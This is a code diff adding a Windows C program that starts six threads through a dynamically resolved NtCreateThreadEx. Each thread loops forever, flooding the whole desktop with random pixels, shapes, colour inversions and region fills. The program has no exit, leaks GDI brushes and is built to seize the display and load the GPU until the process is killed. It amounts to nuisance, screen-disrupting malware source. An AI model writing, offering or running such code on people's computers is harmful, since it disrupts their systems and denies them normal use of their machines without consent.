@@ -1,0 +1,119 @@
+#include <windows.h>
+#include <stdio.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+DWORD WINAPI BurnGPU1(LPVOID lpParam) {
+    HDC hdc = GetDC(NULL);
+    int w = GetSystemMetrics(SM_CXSCREEN);
+    int h = GetSystemMetrics(SM_CYSCREEN);
+    while (1) {
+        for (int y = 0; y < h; y++) {
+            for (int x = 0; x < w; x++) {
+                SetPixel(hdc, x, y, RGB(rand()%256, rand()%256, rand()%256));
+            }
+        }
+        BitBlt(hdc, 0, 0, w, h, NULL, 0, 0, NOTSRCCOPY);
+        StretchBlt(hdc, -50, -50, w+100, h+100, hdc, 0, 0, w, h, NOTSRCCOPY);
+        PlgBlt(hdc, NULL, hdc, 0, 0, w, h, NULL, 0, 0);
+        
+        HDC memDC = CreateCompatibleDC(hdc);
+        HBITMAP bmp = CreateCompatibleBitmap(hdc, w, h);
+        SelectObject(memDC, bmp);
+        for (int pass = 0; pass < 100; pass++) {
+            PatBlt(memDC, 0, 0, w, h, PATINVERT);
+            PatBlt(memDC, 0, 0, w, h, BLACKNESS);
+            PatBlt(memDC, 0, 0, w, h, WHITENESS);
+            BitBlt(hdc, 0, 0, w, h, memDC, 0, 0, SRCCOPY);
+        }
+        DeleteObject(bmp);
+        DeleteDC(memDC);
+    }
+    ReleaseDC(NULL, hdc);
+    return 0;
+}
+
+DWORD WINAPI BurnGPU2(LPVOID lpParam) {
+    while (1) {
+        HDC hdc = GetDC(NULL);
+        int w = GetSystemMetrics(SM_CXSCREEN);
+        int h = GetSystemMetrics(SM_CYSCREEN);
+        
+        HBITMAP bmp = CreateCompatibleBitmap(hdc, 4096, 4096);
+        HDC memDC = CreateCompatibleDC(hdc);
+        SelectObject(memDC, bmp);
+        
+        for (int i = 0; i < 10000; i++) {
+            HBRUSH br = CreateSolidBrush(RGB(rand()%256, rand()%256, rand()%256));
+            HPEN pen = CreatePen(PS_SOLID, rand()%50, RGB(rand()%256, rand()%256, rand()%256));
+            SelectObject(memDC, br);
+            SelectObject(memDC, pen);
+            Ellipse(memDC, rand()%4096, rand()%4096, rand()%4096, rand()%4096);
+            Rectangle(memDC, rand()%4096, rand()%4096, rand()%4096, rand()%4096);
+            RoundRect(memDC, rand()%4096, rand()%4096, rand()%4096, rand()%4096, 50, 50);
+            Pie(memDC, rand()%4096, rand()%4096, rand()%4096, rand()%4096, 0, 0, 0, 0);
+            Chord(memDC, rand()%4096, rand()%4096, rand()%4096, rand()%4096, 0, 0, 0, 0);
+            DeleteObject(br);
+            DeleteObject(pen);
+        }
+        
+        StretchBlt(hdc, 0, 0, w, h, memDC, 0, 0, 4096, 4096, SRCCOPY);
+        StretchBlt(hdc, 0, 0, w, h, memDC, 50, 50, 4000, 4000, NOTSRCCOPY);
+        StretchBlt(hdc, 0, 0, w, h, memDC, 100, 100, 3800, 3800, SRCPAINT);
+        
+        DeleteObject(bmp);
+        DeleteDC(memDC);
+        ReleaseDC(NULL, hdc);
+        Sleep(10);
+    }
+    return 0;
+}
+
+DWORD WINAPI BurnGPU3(LPVOID lpParam) {
+    while (1) {
+        HDC hdc = GetDC(NULL);
+        int w = GetSystemMetrics(SM_CXSCREEN);
+        int h = GetSystemMetrics(SM_CYSCREEN);
+        
+        for (int x = 0; x < w; x += 4) {
+            for (int y = 0; y < h; y += 4) {
+                MoveToEx(hdc, x, y, NULL);
+                LineTo(hdc, x + rand()%100, y + rand()%100);
+                Arc(hdc, x, y, x+rand()%200, y+rand()%200, 0, 0, 0, 0);
+                AngleArc(hdc, x, y, rand()%100, 0, 360);
+            }
+            GdiFlush();
+        }
+        
+        HRGN rgn = CreateRectRgn(0, 0, w, h);
+        SelectClipRgn(hdc, rgn);
+        for (int i = 0; i < 1000; i++) {
+            OffsetClipRgn(hdc, rand()%100-50, rand()%100-50);
+            ExtSelectClipRgn(hdc, rgn, RGN_AND);
+            FillRgn(hdc, rgn, CreateSolidBrush(RGB(rand()%256, rand()%256, rand()%256)));
+        }
+        DeleteObject(rgn);
+        ReleaseDC(NULL, hdc);
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    HANDLE threads[6];
+    for (int i = 0; i < 2; i++) {
+        pNCTE(&threads[i*3], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), BurnGPU1, NULL, 0, 0, 0, 0, NULL);
+        pNCTE(&threads[i*3+1], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), BurnGPU2, NULL, 0, 0, 0, 0, NULL);
+        pNCTE(&threads[i*3+2], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), BurnGPU3, NULL, 0, 0, 0, 0, NULL);
+    }
+    
+    WaitForSingleObject(GetCurrentThread(), INFINITE);
+    return 0;
+}
